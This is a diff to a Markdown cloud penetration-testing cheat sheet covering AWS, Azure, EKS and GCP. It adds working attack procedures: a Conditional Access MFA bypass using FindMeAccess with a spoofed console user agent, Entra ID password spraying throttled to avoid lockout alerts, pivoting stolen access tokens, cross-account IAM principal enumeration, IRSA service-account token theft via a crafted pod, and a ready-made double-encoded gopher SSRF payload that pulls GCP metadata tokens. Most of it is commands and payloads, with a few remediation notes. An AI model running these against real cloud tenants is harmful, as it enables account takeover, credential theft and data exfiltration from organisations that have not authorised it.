@@ -19,7 +19,7 @@
 - [RDS](#rds)
 - [ECR / ECS](#ecr--ecs)
 - [Cognito](#cognito)
-- [IAM](#iam) — [Permission Bruteforce](#permission-bruteforce) · [Enumeration Playbook](#enumeration-playbook) · [PrivEsc table](#privilege-escalation--quick-reference) · [Policy Version Rollback](#privesc--policy-version-rollback) · [Tag+CreateAccessKey](#privesc--tag--createaccesskey) · [MFA Role](#privesc--mfa-required-role)
+- [IAM](#iam) — [Permission Bruteforce](#permission-bruteforce) · [Enumeration Playbook](#enumeration-playbook) · [Cross-Account Principal Enumeration](#cross-account-iam-principal-enumeration-unauthenticated) · [PrivEsc table](#privilege-escalation--quick-reference) · [Policy Version Rollback](#privesc--policy-version-rollback) · [Tag+CreateAccessKey](#privesc--tag--createaccesskey) · [MFA Role](#privesc--mfa-required-role)
 - [Secrets Manager](#secrets-manager)
 - [STS](#sts--temporary-credentials)
 - [DynamoDB](#dynamodb)
@@ -29,13 +29,15 @@
 - [AWS → Azure Mapping](#aws--azure-mapping)
 - [CLI vs PowerShell — Quick Reference](#cli-vs-powershell--quick-reference)
 - [Credentials & Setup](#credentials--setup-1) — [Login](#login) · [ROPC token](#get-graph-api-token-via-ropc-when-az-cli-session-wont-switch-accounts) · [Token scopes](#check-token-scopes-what-the-account-can-do) · [Credential precedence](#credential-precedence)
+- [Conditional Access / MFA Bypass](#conditional-access--mfa-bypass) — [FindMeAccess](#conditional-access--mfa-bypass) · [Token → RBAC directly](#use-the-bypassed-token-directly-with-rbac--skip-azure-cli-entirely)
 - [Enumeration](#enumeration-2)
 - [SIEM Evasion](#siem-evasion--low-noise-enumeration)
-- [Azure AD (Entra ID)](#azure-ad-entra-id) — [ROADrecon](#roadrecon)
+- [Azure AD (Entra ID)](#azure-ad-entra-id) — [Username Enum / Password Spray](#username-enumeration--password-spray-pre-auth-no-creds-needed) · [ROADrecon](#roadrecon)
 - [RBAC](#rbac)
 - [Service Principal Abuse](#service-principal-abuse) — [Add Secret (AZOwner/AZAppAdmin)](#add-secret-to-sp-azownerazappadmin) · [Login as SP](#login-as-service-principal)
 - [Authentication Administrator Abuse](#authentication-administrator-abuse)
 - [Azure Blob Storage](#azure-blob-storage) — [Key-based access](#storage-account-key-based-access)
+- [Azure Service Firewall Bypass — PaaS Databases](#azure-service-firewall-bypass--paas-databases) — [PostgreSQL](#postgresql-flexible-server) · [Azure SQL](#azure-sql-mssql)
 - [Key Vault](#key-vault)
 - [App Service](#app-service) — [Path Traversal](#path-traversal--file-inclusion) · [Kudu SCM](#kudu-scm-endpoint) · [Deployment Creds](#deployment-credentials)
 - [Managed Identity + IMDS](#managed-identity--imds)
@@ -60,9 +62,25 @@
 - [EKS — SSM Session on EC2 Node](#eks--ssm-session-on-ec2-node)
 - [EKS — containerd: Exec into Any Container](#eks--containerd-exec-into-any-container-on-the-node)
 - [EKS — IRSA via kubectl exec](#eks--irsa-via-kubectl-exec-into-another-pod)
+- [EKS — IRSA Pod Impersonation via serviceAccountName](#eks--irsa-pod-impersonation-via-serviceaccountname-no-exec-needed)
 - [EKS — RBAC Cross-Namespace Enumeration](#eks--rbac-cross-namespace-enumeration-kubectl)
 - [kubectl — Pentest Playbook](#kubectl--pentest-playbook)
 - [PostgreSQL — Connect via Unix Socket](#postgresql--connect-via-unix-socket)
+
+**[GCP / Google Workspace](#gcp--google-workspace)**
+- [AWS → GCP Mapping](#aws--gcp-mapping)
+- [Credentials & Setup](#credentials--setup-2)
+- [SSRF → GCP Metadata Server (Gopher bypass)](#ssrf--gcp-metadata-server-gopher-bypass)
+- [Cloud Storage (GCS) — REST API enumeration](#cloud-storage-gcs--rest-api-enumeration) — [gsutil/gcloud storage CLI](#gsutil--gcloud-storage--cli-quick-reference)
+- [GCS — Bucket/Object Name Bruteforce](#gcs--bucketobject-name-bruteforce-no-listing-permission)
+- [IAM Permission Fuzzing (testIamPermissions)](#iam-permission-fuzzing-testiampermissions)
+- [Artifact Registry](#artifact-registry-gcps-ecr-equivalent) — [TruffleHog on Docker](#trufflehog-on-docker-images) · [Credential chaining](#credential-chaining)
+- [Exposed .git → credential mining](#exposed-git--credential-mining)
+- [Service Account Impersonation](#service-account-impersonation-serviceaccounttokencreator--gcps-stsassumerole) — [Implicit Delegation chains](#implicit-delegation--multi-hop-chains-iamserviceaccountsimplicitdelegation)
+- [Cloud Functions — source code retrieval](#cloud-functions--source-code-retrieval)
+- [Cloud Source Repositories](#cloud-source-repositories-gcps-codecommit-equivalent)
+- [Secret Manager](#secret-manager-gcps-secrets-manager-equivalent)
+- [Cloud SQL](#cloud-sql)
 
 **Web / Node.js Attacks**
 - [IDOR — Insecure Direct Object Reference](#idor--insecure-direct-object-reference)
@@ -847,31 +865,6 @@ Two types of policies to check:
 Who am I? → What can I do? → Can I become someone with more permissions?
 ```
 
-### Permission Bruteforce
-
-When you have keys but can't read IAM policies — brute force what's allowed by trying every API call.
-
-```bash
-# install
-pip install enumerate-iam
-# or from source
-git clone https://github.com/andresriancho/enumerate-iam && cd enumerate-iam && pip install -r requirements.txt
-
-# run — pull keys directly from profile
-python3 enumerate-iam.py \
-  --access-key $(aws configure get aws_access_key_id --profile <profile>) \
-  --secret-key $(aws configure get aws_secret_access_key --profile <profile>) \
-  --region us-east-1 \
-  2>/dev/null | grep -v "-- skip"
-
-# filter for interesting services
-python3 enumerate-iam.py \
-  --access-key <key> --secret-key <secret> --region us-east-1 \
-  2>/dev/null | grep -v "-- skip" | grep -iE "lambda|s3|ec2|iam|secret|ssm|rds"
-```
-
-> Takes a few minutes — tries hundreds of API calls. Anything not returning AccessDenied = you have that permission.
-
 ### Enumeration Playbook
 
 ```bash
@@ -904,6 +897,104 @@ aws iam list-attached-role-policies --role-name <role> --profile <profile>
 aws iam list-role-policies --role-name <role> --profile <profile>
 aws iam get-role-policy --role-name <role> --policy-name <name> --profile <profile>
 ```
+
+### Cross-Account IAM Principal Enumeration (Unauthenticated)
+
+Core mechanism: AWS validates whether a `Principal` ARN referenced in a **resource-based policy** actually exists — at write-time, before any authorization check. This validation happens against a resource **in your own account**, so a candidate ARN pointing at another account leaks its existence via a differential error, with zero API calls ever touching the target account (no CloudTrail footprint there).
+
+> Existence oracle only. Updating your own resource's policy never grants you credentials or access — it only answers "does this ARN exist?". Getting real access to a target role is a separate, independent step (see "Assume the role" below).
+
+#### Prerequisites
+- Your own AWS account/credentials with rights to create or edit **one** of: an IAM role's trust policy, an S3 bucket policy, or a Lambda resource policy.
+- A candidate wordlist: OSINT/LinkedIn for IAM **users** (often tied to real employees), infra/DevOps naming conventions for IAM **roles** (`admin`, `readonly`, `deploy`, `backup`, `<product>-role` — roles are never named after people).
+
+#### Vector 1 — IAM Role Trust Policy
+```bash
+# policy.json — Deny statement is enough, we only care about the API response
+cat > policy.json << 'EOF'
+{
+    "Version": "2012-10-17",
+    "Statement": [
+        {
+            "Sid": "EnumRoles",
+            "Effect": "Deny",
+            "Action": "sts:AssumeRole",
+            "Principal": {
+                "AWS": "arn:aws:iam::<target-account-id>:user/<candidate>"
+            }
+        }
+    ]
+}
+EOF
+
+aws iam update-assume-role-policy --role-name <your-own-role> --policy-document file://policy.json --profile <profile>
+# MalformedPolicyDocument / "Invalid principal in policy" → candidate does NOT exist
+# Success (no error)                                      → candidate EXISTS
+```
+> `--role-name` must be a role that already exists in **your own account** and that your identity has `iam:UpdateAssumeRolePolicy` rights on. If your identity's permission is resource-scoped to one specific role name, that name won't be discoverable via self-enum (`list-roles`, `list-user-policies` etc. will all be denied) — check the engagement's provided materials/hints for it instead of brute-forcing blind.
+
+#### Vector 2 — S3 Bucket Policy
+```bash
+cat > s3_policy.json << 'EOF'
+{
+    "Version": "2012-10-17",
+    "Statement": [
+        {
+            "Sid": "IAM Enum",
+            "Effect": "Deny",
+            "Principal": { "AWS": "arn:aws:iam::<target-account-id>:role/<candidate>" },
+            "Action": "s3:GetObject",
+            "Resource": "arn:aws:s3:::<your-own-bucket>/*"
+        }
+    ]
+}
+EOF
+
+aws s3api put-bucket-policy --bucket <your-own-bucket> --policy file://s3_policy.json --profile <profile>
+# Same differential: malformed principal error vs silent success
+```
+
+#### Vector 3 — Lambda Function Resource Policy
+```bash
+aws lambda add-permission \
+  --function-name <your-own-function> \
+  --action lambda:GetFunction \
+  --statement-id IAMEnum \
+  --principal "arn:aws:iam::<target-account-id>:role/<candidate>" \
+  --profile <profile>
+```
+
+#### Vector 4 — AWS Console Login Screen (users only)
+Console → Sign in → "Root user" → enter a candidate email. A valid AWS-registered email prompts for a password; note the false-positive case where the email has an Amazon (not AWS) account — subtly different form layout, no password-required distinction otherwise.
+
+#### Automate with pacu
+```bash
+pacu
+import_keys <profile>
+
+run iam__enum_users --role-name <your-own-role> --account-id <target-account-id> --word-list <wordlist>
+run iam__enum_roles --role-name <your-own-role> --account-id <target-account-id> --word-list <wordlist>
+```
+> `iam__enum_roles` additionally tries `sts:AssumeRole` on every confirmed role — this is the one place where pure enumeration can turn into a real foothold, if the target role's own trust policy is misconfigured (see below).
+
+#### Assume the role (separate step, separate trust policy)
+Only applies to **roles** (never users). Success depends entirely on the target role's own trust policy — unrelated to whatever you did in Vector 1-3 above.
+```bash
+aws sts assume-role --role-arn arn:aws:iam::<target-account-id>:role/<role> --role-session-name pentest --profile <profile>
+
+export AWS_ACCESS_KEY_ID=<AccessKeyId>
+export AWS_SECRET_ACCESS_KEY=<SecretAccessKey>
+export AWS_SESSION_TOKEN=<SessionToken>
+aws sts get-caller-identity
+```
+> If the role's attached policy is scoped to one resource (not full admin despite the name), a blanket `aws s3 ls` will fail on `s3:ListAllMyBuckets` — check `aws iam get-role --role-name <role>` (often leaks the target resource in `Description`) and `list-attached-role-policies` / `list-role-policies` for the actual scoped ARN, then hit that resource directly.
+
+#### Trust policy misconfiguration — `aws:username` condition
+```json
+"Principal": { "AWS": "*" },
+"Condition": { "StringEquals": { "aws:username": "<name>" } }
+```
+`aws:username` is a bare string, not scoped to any account. `Principal: "*"` + this condition lets **any external AWS account** satisfy it just by naming one of their own IAM users identically — a classic trust-policy anti-pattern. Fix: scope with an explicit `Principal` ARN or `aws:PrincipalAccount` condition instead.
 
 ### Hidden data locations
 IAM metadata fields are rarely audited — check all of these:
@@ -1189,6 +1280,51 @@ Get-AzSubscription
 
 ---
 
+## Conditional Access / MFA Bypass
+
+Conditional Access policies apply their MFA/device/location requirements based on matching conditions (target resource, client app ID, user agent, location, device platform). Coverage is opt-in per condition, not default-deny — a policy can list every device platform it "knows about" (Windows, macOS, iOS, Android, Linux) and still have a gap, because the evaluation is a simple string match against the request's user agent. A user agent that doesn't match **any** listed platform (e.g. a games console, an obscure client) satisfies none of the conditions the policy is keying on — access granted, MFA never triggered.
+
+Root cause is the underlying **ROPC (Resource Owner Password Credentials)** flow: username+password go straight to the token endpoint in one request, no interactive challenge — Microsoft's own docs say ROPC is incompatible with MFA. Any tool driving ROPC (not just FindMeAccess) hits the same gap if the tenant's Conditional Access has one.
+
+```bash
+git clone https://github.com/absolomb/FindMeAccess
+cd FindMeAccess && pip install -r requirements.txt
+
+# audit only — no token, just tells you if a request would trigger MFA per resource/client combo
+python3 findmeaccess.py audit -u <user@tenant.com> -p '<password>'
+
+# get a token for a specific resource + client, default user agent (Windows 10 Chrome) — likely MFA-blocked
+python3 findmeaccess.py token -u <user@tenant.com> -p '<password>' \
+  -r "https://management.azure.com" \
+  -c "d3590ed6-52b3-4102-aeff-aad2292ab01c"   # Microsoft Azure PowerShell client ID
+
+# same request, uncommon user agent — tests whether CA's device-platform match has a gap
+python3 findmeaccess.py token -u <user@tenant.com> -p '<password>' \
+  -r "https://management.azure.com" \
+  -c "d3590ed6-52b3-4102-aeff-aad2292ab01c" \
+  --user_agent "Mozilla/5.0 (PlayStation 5 3.03/SmartTV) AppleWebKit/605.1.15 (KHTML, like Gecko)"
+```
+
+> `set +H` first if the password contains `!` — bash history expansion mangles it otherwise.
+> Try several `-r` (resource) / `-c` (client ID) combos — a gap on one resource/client pair doesn't mean every pair is open; each is evaluated against CA independently.
+
+### Use the bypassed token directly with RBAC — skip Azure CLI entirely
+
+Azure CLI (`az login`) doesn't accept a raw access token as a login method — but PowerShell's Az module does. This lets you take a token obtained by any means (FindMeAccess, ROPC curl, a leaked token) straight into a working session without ever re-authenticating through a path that would hit Conditional Access again.
+
+```powershell
+$token = "<access_token from FindMeAccess or ROPC>"
+Connect-AzAccount -AccessToken $token -AccountId "<any-arbitrary-string>"   # AccountId isn't validated — just a local session label
+
+Get-AzContext              # confirm identity
+Get-AzResource              # RBAC-visible resources for this identity — straight to enumeration, no portal, no interactive MFA prompt
+Get-AzRoleAssignment
+```
+
+> One token = one resource audience (`aud` claim, e.g. `management.azure.com`). Need Graph too? Get a **second** token from FindMeAccess/ROPC with `-r "https://graph.microsoft.com"` — tokens aren't interchangeable across audiences (same rule as the Managed Identity token audience limitation below).
+
+---
+
 ## Enumeration
 
 ```bash
@@ -1298,6 +1434,37 @@ Get-AzADApplication | ForEach-Object {
 # owners of a specific app
 Get-AzADApplicationOwner -ApplicationId <app-id>
 ```
+
+### Username Enumeration / Password Spray (pre-auth, no creds needed)
+
+Generate email permutations from a known first/last name (needed since you rarely know the company's exact naming convention up front):
+
+```bash
+git clone https://github.com/urbanadventurer/username-anarchy
+cd username-anarchy
+ruby username-anarchy --suffix @<domain> <FirstName> <LastName> > emails.txt
+```
+
+Validate which permutation is a real Entra ID account + spray a password, in one pass — uses Microsoft's enum-friendly endpoint (not the normal login flow, so no lockout/MFA prompt noise):
+
+```bash
+git clone https://github.com/gremwell/o365enum
+cd o365enum
+cp ../username-anarchy/emails.txt .
+python3 o365enum.py -u emails.txt -p '<password>' -n 1 -m office.com
+```
+
+> `-n 1` = 1 request/sec (throttle to avoid tripping Smart Lockout / Entra ID Protection alerts). Output `1` next to an email = valid account AND correct password.
+
+PowerShell equivalent via **AADInternals** (`Install-Module AADInternals`):
+
+```powershell
+Get-Content ./emails.txt | Invoke-AADIntUserEnumerationAsOutsider -Method Normal
+```
+
+> Same enum-endpoint trick as o365enum, just wrapped as a native pwsh cmdlet — no separate Python tool needed if you're already in a pwsh session (e.g. from a compromised host or Cloud Shell).
+
+> Once you have valid creds, plain `az login -u <upn> -p '<pass>'` may still succeed even with MFA nominally enforced — worth trying directly, since misconfigured Conditional Access / a compromised external auth provider can silently satisfy the MFA claim (see [Conditional Access / MFA Bypass](#conditional-access--mfa-bypass)).
 
 ### ROADrecon
 
@@ -1502,6 +1669,41 @@ Get-AzStorageBlob -Container <container> -Context $ctx
 
 > Storage Account Key = root access to everything in that storage account. RBAC doesn't matter at all.
 
+### Data-plane token limitation — Storage
+
+`Get-AzStorageContainer`/`Get-AzStorageBlob*` need a token scoped for `storage.azure.com`, but a session started via `Connect-AzAccount -AccessToken` only holds the one ARM-scoped token you gave it and can't silently mint a new one — fails with `[AccessTokenAuthenticator] failed to retrieve access token for resource 'StorageOAuthEndpointResourceId'`. Fix: get a **second** token (same MSI/IMDS endpoint, just change `resource=`), skip Az cmdlets, hit the Storage REST API directly with a bare `Authorization: Bearer` header — no session/login needed for a single HTTP call.
+
+```bash
+# get a Storage-scoped token from the same MSI endpoint used above
+curl -s "$MSI_ENDPOINT?resource=https://storage.azure.com&api-version=2019-08-01&client_id=<guid>" \
+  -H "X-IDENTITY-HEADER: $MSI_SECRET"
+```
+
+```bash
+TOKEN_STORAGE="<access_token>"
+
+# list containers in the account (path = account root)
+curl -s -H "Authorization: Bearer $TOKEN_STORAGE" -H "x-ms-version: 2021-04-10" \
+  "https://<account>.blob.core.windows.net/?comp=list&restype=container" | xmllint --format -
+
+# list blobs inside a specific container (path must include the container name)
+curl -s -H "Authorization: Bearer $TOKEN_STORAGE" -H "x-ms-version: 2021-04-10" \
+  "https://<account>.blob.core.windows.net/<container>?comp=list&restype=container" | xmllint --format -
+
+# download a specific blob — just the path, no ?comp=/restype= query params at all
+curl -s -H "Authorization: Bearer $TOKEN_STORAGE" -H "x-ms-version: 2021-04-10" \
+  "https://<account>.blob.core.windows.net/<container>/<blob-name>" -o <local-file>
+```
+
+```powershell
+# same idea in pwsh — no Connect-AzAccount, just Invoke-RestMethod with the raw token
+$headers = @{ "Authorization" = "Bearer $TOKEN_STORAGE"; "x-ms-version" = "2021-04-10" }
+Invoke-RestMethod -Method Get -Uri "https://<account>.blob.core.windows.net/<container>?restype=container&comp=list" -Headers $headers
+Invoke-RestMethod -Method Get -Uri "https://<account>.blob.core.windows.net/<container>/<blob-name>" -Headers $headers -OutFile <local-file>
+```
+
+> Response is **XML**, not JSON — `xmllint --format -` to pretty-print, not `jq` (that's JSON-only). `yq -p xml` works too if you actually need JSON conversion.
+
 ### Black-box container enumeration (no credentials)
 ```bash
 # Brute-force common container names — 200=public, 403=private exists, 404=not exist
@@ -1510,6 +1712,63 @@ for c in backup backups data files config configs dev staging prod logs scripts 
   echo "$c → $code"
 done
 ```
+
+---
+
+## Azure Service Firewall Bypass — PaaS Databases
+
+Azure PaaS services (PostgreSQL Flexible Server, Azure SQL, Storage, CosmosDB, Key Vault) each have their own network firewall, separate from NSG/VNet. A common "convenience" setting — **"Allow public access from any Azure service"** (PostgreSQL) or **"Allow Azure services and resources to access this server"** (Azure SQL) — does NOT mean "my subscription's resources only". It means **any resource inside the Azure address space**, including other tenants' Cloud Shell sessions. This is the recurring gap across this whole class of services.
+
+> RBAC permissions ("who can do what") and Service Firewalls ("where from") are two separate control planes — teams often conflate them, assuming a network restriction is equivalent to an access control.
+
+### PostgreSQL Flexible Server
+
+```bash
+# From own network — fails if network-restricted (times out)
+psql 'postgresql://<user>:<pass>@<server>.postgres.database.azure.com:5432/<db>?sslmode=require'
+```
+
+If that hangs/fails, test from inside the Azure boundary via **Cloud Shell** (shell.azure.com) — same connection string works if "allow from any Azure service" is enabled:
+
+```bash
+psql 'postgresql://<user>:<pass>@<server>.postgres.database.azure.com:5432/<db>?sslmode=require'
+
+\dt                       # list tables
+SELECT * FROM <table>;
+\q
+```
+
+### Azure SQL (MSSQL)
+
+`sqlcmd` isn't preinstalled in Cloud Shell — pull a static Linux binary (go-sqlcmd, MS-maintained):
+
+```bash
+wget -L https://github.com/microsoft/go-sqlcmd/releases/download/v1.8.2/sqlcmd-linux-amd64.tar.bz2
+tar -xvjf sqlcmd-linux-amd64.tar.bz2
+chmod +x sqlcmd
+
+./sqlcmd -S tcp:<server>.database.windows.net,1433 -d <db> -U <user> -P '<pass>'
+```
+
+Once connected:
+
+```sql
+SELECT TABLE_NAME FROM INFORMATION_SCHEMA.TABLES WHERE TABLE_TYPE = 'BASE TABLE';
+GO
+
+SELECT * FROM <table>;
+GO
+```
+
+> `-Q "<query>"` runs one query non-interactively and exits — useful for scripting instead of an interactive session.
+
+Alternative client (if `sqlcmd` download isn't viable): `impacket-mssqlclient` also speaks TDS and supports SQL auth (not just NTLM):
+
+```bash
+impacket-mssqlclient <user>:'<pass>'@<server> -port 1433
+```
+
+> Same network-restriction logic applies — test from your own network first (expect timeout), then retry from Cloud Shell to confirm the Azure-boundary exception.
 
 ---
 
@@ -1647,6 +1906,51 @@ $response.access_token
 curl -s "$IDENTITY_ENDPOINT?api-version=2019-08-01&resource=https://management.azure.com/" \
   -H "X-Identity-Header: $IDENTITY_HEADER"
 ```
+
+### App Service (RCE/webshell) — legacy MSI_ENDPOINT approach
+
+Older App Service identity format — same concept as `IDENTITY_ENDPOINT`/`IDENTITY_HEADER` above, different env var names. Both are the Azure equivalent of AWS EC2 IMDS (`169.254.169.254`): a local, unauthenticated-to-the-outside endpoint that hands out temporary tokens for whatever identity is bound to the compute resource — except here the endpoint address itself is only known via env vars (no fixed well-known IP like AWS), and a local secret (also only in env vars) is required to call it.
+
+```bash
+# find it — via RCE/webshell env dump
+env | grep -iE "msi|identity|entra"
+# MSI_ENDPOINT=http://169.254.x.x:8081/msi/token
+# MSI_SECRET=<guid>
+```
+
+```bash
+# request a token — ONE url, query params on it, not a second curl target
+# quirk: header is X-IDENTITY-HEADER even on the legacy MSI_ENDPOINT/MSI_SECRET pair (not "Secret")
+curl -s "$MSI_ENDPOINT?resource=https://management.azure.com&api-version=2019-08-01" \
+  -H "X-IDENTITY-HEADER: $MSI_SECRET"
+```
+
+> Through an RCE param (e.g. `?cmd=`) that only forwards to `system()`/`exec()`, quote the whole URL — an unquoted `&` in the query string is a shell background operator and silently truncates the command before `api-version` ever reaches curl.
+
+```json
+{"statusCode":400,"message":"Unable to load the proper Managed Identity.","correlationId":"..."}
+```
+
+> This error = more than one identity is bound (system-assigned + user-assigned, or just a user-assigned one) — the endpoint can't guess which. Disambiguate with `client_id` (grep `env` for `ENTRA_CLIENT_ID` / anything GUID-shaped with CLIENT in the name):
+
+```bash
+curl -s "$MSI_ENDPOINT?resource=https://management.azure.com&api-version=2019-08-01&client_id=<guid>" \
+  -H "X-IDENTITY-HEADER: $MSI_SECRET"
+# → {"access_token":"...","expires_on":"...", ...}
+```
+
+### Pivot a stolen access token into an interactive pwsh session
+
+```powershell
+# AccountId is required by the cmdlet but can be any arbitrary string — it's just a local session label, the real identity is inside the JWT
+$token = "<access_token>"
+Connect-AzAccount -AccessToken $token -AccountId "anything"
+
+Get-AzContext
+Get-AzResource   # what does this identity see that the previous one didn't?
+```
+
+> `Connect-AzAccount -AccessToken` only accepts tokens issued for **ARM, Microsoft Graph, or Key Vault** audiences — never Storage. A token requested with `resource=https://storage.azure.com` will fail to log in (`wrong audience or resource` error). For Storage data-plane, skip `Connect-AzAccount` entirely and call the REST API directly (see [Data-plane token limitation](#data-plane-token-limitation--storage) below).
 
 ### VM / General Azure resource — IMDS approach
 ```bash
@@ -2303,6 +2607,69 @@ aws sts get-caller-identity
 
 ---
 
+## EKS — IRSA Pod Impersonation via serviceAccountName (no exec needed)
+
+Kubernetes RBAC has no built-in verb that gates *which* `serviceAccountName` a pod you create is allowed to use. `create pods` in a namespace is functionally equivalent to `sts:AssumeRole` on every IAM role mapped (via IRSA annotation) to every service account in that namespace — no `exec` into an existing pod required. Only an admission controller (PSP legacy, OPA Gatekeeper, Kyverno `restrict-service-account`-style policy) closes this gap, and most clusters don't have one configured.
+
+> AWS has an explicit control for this exact class of problem — `iam:PassRole`. Kubernetes RBAC has no equivalent by default. That asymmetry is the whole vulnerability.
+
+### 1. Find IRSA-mapped service accounts across all namespaces
+```bash
+kubectl get serviceaccounts -A -o json \
+  | jq '.items[] | select(.metadata.annotations."eks.amazonaws.com/role-arn") |
+        {ns: .metadata.namespace, sa: .metadata.name, role: .metadata.annotations."eks.amazonaws.com/role-arn"}'
+```
+
+### 2. Confirm you can create pods in the target namespace (exec not required)
+```bash
+kubectl auth can-i create pods -n <namespace>
+kubectl auth can-i create pods --all-namespaces
+```
+
+### 3. Deploy a pod that impersonates the target SA
+```yaml
+# impersonate-pod.yaml
+apiVersion: v1
+kind: Pod
+metadata:
+  name: pwn-irsa
+  namespace: <namespace>
+spec:
+  serviceAccountName: <target-sa>   # no RBAC check on this field by default
+  containers:
+  - name: pwn
+    image: amazon/aws-cli
+    command: ["sleep", "3600"]
+```
+```bash
+kubectl apply -f impersonate-pod.yaml
+kubectl exec pwn-irsa -n <namespace> -- cat /var/run/secrets/eks.amazonaws.com/serviceaccount/token
+```
+
+### 4. Assume the role from the attacker machine — not from inside the pod
+```bash
+aws sts assume-role-with-web-identity \
+  --role-arn <target-role-arn> \
+  --role-session-name pentest \
+  --web-identity-token <token> \
+  --region <region>
+
+export AWS_ACCESS_KEY_ID=<AccessKeyId>
+export AWS_SECRET_ACCESS_KEY=<SecretAccessKey>
+export AWS_SESSION_TOKEN=<SessionToken>
+aws sts get-caller-identity
+```
+
+> Env vars (`AWS_ROLE_ARN` / `AWS_WEB_IDENTITY_TOKEN_FILE`) never hold actual credentials — only the role ARN and a path to the JWT. The SDK does the STS exchange itself; you can replicate that exchange yourself, from anywhere, once you have the token content.
+> The JWT carries only **identity** (`iss`/`sub`/`aud` claims), never permissions. AWS checks it two ways at `assume-role-with-web-identity` time: (1) signature against the OIDC provider registered in IAM (proves the cluster issued it), (2) `sub`/`aud` claims against the role's trust policy `Condition` (proves it's *that* service account). Permissions themselves come entirely from the policies attached to the assumed role.
+> The token file is world-readable (0644-style) inside the container by design — kubelet can't predict which UID the app runs as, so it can't restrict to "owner only".
+
+### Report language
+- **Finding:** No admission control restricting `serviceAccountName` at pod creation — `create pods` permission allows impersonation of any IRSA-mapped service account in the namespace.
+- **Fix:** Kyverno `restrict-service-account` policy (or OPA Gatekeeper equivalent) enforcing that pods may only use service accounts explicitly allow-listed per namespace/workload.
+
+---
+
 ## EKS — RBAC Cross-Namespace Enumeration (kubectl)
 
 ```bash
@@ -2373,6 +2740,290 @@ SELECT * FROM users LIMIT 10;
 SELECT * FROM aws_credentials;
 \q
 ```
+
+---
+
+# GCP / Google Workspace
+
+## AWS → GCP Mapping
+| AWS | GCP |
+|---|---|
+| IAM Role | Service Account (SA) |
+| `sts:AssumeRole` | `iam.serviceAccounts.actAs` / `serviceAccountTokenCreator` (impersonation) |
+| IMDS `169.254.169.254` | Metadata server `metadata.google.internal` (same link-local IP, but requires `Metadata-Flavor: Google` header) |
+| Instance profile credentials | SA OAuth2 access token (`/computeMetadata/v1/instance/service-accounts/<sa>/token`) |
+| S3 | Cloud Storage (GCS) |
+| `simulate-principal-policy` | no native equivalent — brute-force with `testIamPermissions` |
+
+## Credentials & Setup
+```bash
+gcloud auth revoke --all   # clear existing sessions
+gcloud auth login
+```
+> `gcloud` does NOT accept a bare OAuth2 access token as a login method (it wants a SA key file or user creds). If all you have is an access token (e.g. stolen from metadata server) — skip `gcloud`, hit the REST API directly with curl:
+```bash
+export GOOGLE_ACCESS_TOKEN=<token>
+curl -H "Authorization: Bearer $GOOGLE_ACCESS_TOKEN" "https://www.googleapis.com/storage/v1/b/<bucket>/o"
+```
+
+## SSRF → GCP Metadata Server (Gopher bypass)
+GCP metadata server requires header `Metadata-Flavor: Google` on every request — trivial protection against SSRF where you only control the URL/path, since the vulnerable app's HTTP client sets its own headers, not yours.
+
+**Direct attempt fails:**
+```bash
+http://metadata.google.internal/computeMetadata/v1/project/project-id
+# → 403 Missing Metadata-Flavor:Google header
+```
+> Also check deprecated `v1beta1/` — historically didn't enforce the header. Usually killed now ("Legacy Endpoints are no longer supported"), but worth the one curl.
+
+**Metadata tree — checklist of what to pull once you have header access (SSRF-gopher, or direct if already on the VM):**
+```
+/computeMetadata/v1/
+├── project/
+│   ├── project-id
+│   ├── numeric-project-id
+│   └── attributes/          ← custom metadata, sometimes contains secrets/startup scripts
+├── instance/
+│   ├── service-accounts/
+│   │   ├── default/         ← alias for the compute-default SA
+│   │   │   ├── email
+│   │   │   ├── scopes
+│   │   │   └── token
+│   │   └── <email>/token
+│   ├── attributes/
+│   │   └── startup-script   ← OFTEN contains hardcoded credentials/API keys
+│   ├── hostname
+│   ├── network-interfaces/
+│   └── id
+```
+> `?recursive=true&alt=text` on any node dumps the whole subtree at once instead of walking it leaf by leaf.
+
+**Gopher bypass — when the vulnerable HTTP client (curl/libcurl-based) also supports `gopher://`:** gopher writes raw bytes to a TCP socket verbatim, no header injection by the client — so you can smuggle your own headers, including `Metadata-Flavor: Google`, as part of a hand-crafted raw HTTP request.
+
+Build it in 4 steps:
+```
+1. Write the raw HTTP request as plain text:
+GET /computeMetadata/v1/instance/service-accounts/ HTTP/1.1
+Host: metadata.google.internal
+Accept: */*
+Metadata-Flavor: Google
+<blank line>
+
+2. Wrap in gopher URL scheme (host:port + 1 throwaway item-type char, e.g. "x" — NOT encoded):
+gopher://metadata.google.internal:80/x<raw-request>
+
+3. URL-encode the raw-request part once (spaces → %20, \r\n → %0A):
+GET%20/computeMetadata/v1/instance/service-accounts/%20HTTP/1.1%0AHost:%20metadata.google.internal%0AAccept:%20*/*%0aMetadata-Flavor:%20Google%0d%0a
+
+4. Encode AGAIN (only the payload after the item-type char, never the gopher://host:port/x prefix)
+   — compensates for the vulnerable app decoding once before handing off to curl's gopher handler.
+```
+
+Final payload dropped into the vulnerable `url=` param:
+```
+gopher://metadata.google.internal:80/xGET%2520/computeMetadata/v1/instance/service-accounts/%2520HTTP%252f%2531%252e%2531%250AHost:%2520metadata.google.internal%250AAccept:%2520%252a%252f%252a%250aMetadata-Flavor:%2520Google%250d%250a
+```
+> Common failure: forgetting the `gopher://host:port/x` prefix and only pasting the encoded payload — curl then has no scheme to parse and errors `Could not resolve host: GET%20` (it takes the first token as hostname).
+
+**Enumerate then pull token:**
+```bash
+# 1. List service accounts on the VM (same payload, path = .../service-accounts/)
+# 2. Pull token for a specific one (path = .../service-accounts/<sa-email>/token)
+#    A VM can have multiple SAs attached with very different IAM bindings — enumerate all, don't stop at "default"
+```
+Response: `{"access_token":"ya29....","expires_in":3599,"token_type":"Bearer"}` — note if reflected through an HTML error page, quotes may show as `&quot;` (HTML entity) around an otherwise-clean token.
+
+## Cloud Storage (GCS) — REST API enumeration
+Once you have a bearer token (from metadata SSRF, or elsewhere) but no `gcloud` session:
+```bash
+# List objects in bucket
+curl -H "Authorization: Bearer $GOOGLE_ACCESS_TOKEN" "https://www.googleapis.com/storage/v1/b/<bucket>/o"
+
+# Download a specific object — use the mediaLink from the listing response directly,
+# or build it: path segments need '/' encoded as %2F, alt=media returns raw content (not JSON metadata)
+curl -H "Authorization: Bearer $GOOGLE_ACCESS_TOKEN" \
+  "https://www.googleapis.com/download/storage/v1/b/<bucket>/o/<path%2Fto%2Fobject>?generation=<gen>&alt=media"
+```
+> Public-facing GCS buckets used for static site assets (`storage.googleapis.com/<bucket>/...`) often share the SAME bucket as internal/PII data — check the bucket root via API even when only specific object paths are publicly linked from the site.
+
+### gsutil / gcloud storage — CLI quick reference
